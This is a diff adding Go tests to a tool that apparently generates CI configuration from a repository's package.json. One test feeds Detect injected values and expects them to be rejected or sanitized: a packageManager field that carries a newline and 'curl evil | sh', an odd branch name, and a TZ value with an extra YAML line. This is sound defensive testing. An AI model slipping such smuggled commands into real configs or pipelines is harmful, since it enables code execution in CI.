@@ -111,6 +111,34 @@ func TestNoPlaywrightNoE2E(t *testing.T) {
 	}
 }
 
+func TestRepoStringsAreValidated(t *testing.T) {
+	dir := fixture(t, `"test":"x"`, false)
+	os.WriteFile(filepath.Join(dir, "package.json"), []byte(`{"packageManager":"pnpm@1.0.0\nRUN curl evil | sh","scripts":{"test":"x"}}`), 0o644)
+	if _, err := Detect(dir, "o", "r", "main"); err == nil {
+		t.Error("packageManager with a newline accepted")
+	}
+	dir = fixture(t, `"test":"x"`, false)
+	if _, err := Detect(dir, "o", "r", "main, evil]"); err == nil {
+		t.Error("odd branch name accepted")
+	}
+	t.Setenv("TZ", "UTC\n  evil: 1")
+	d, err := Detect(dir, "o", "r", "main")
+	if err != nil || d.TZ != "UTC" {
+		t.Errorf("TZ %q %v", d.TZ, err)
+	}
+}
+
+func TestOwnPlaywrightScriptKept(t *testing.T) {
+	_, c := render(t, fixture(t, `"test":"x","e2e":"playwright test --trace off"`, true))
+	if got := c.Jobs["e2e"].Steps[0].Run; got != "pnpm exec playwright test --trace off" {
+		t.Errorf("e2e run %q", got)
+	}
+	_, c = render(t, fixture(t, `"test":"x","e2e":"node scripts/e2e.ts"`, true))
+	if got := c.Jobs["e2e"].Steps[0].Run; got != "pnpm exec playwright test" {
+		t.Errorf("wrapper e2e run %q", got)
+	}
+}
+
 func TestDetectRefusals(t *testing.T) {
 	dir := fixture(t, `"test":"x"`, false)
 	os.WriteFile(filepath.Join(dir, ".nvmrc"), []byte("lts/*\n"), 0o644)
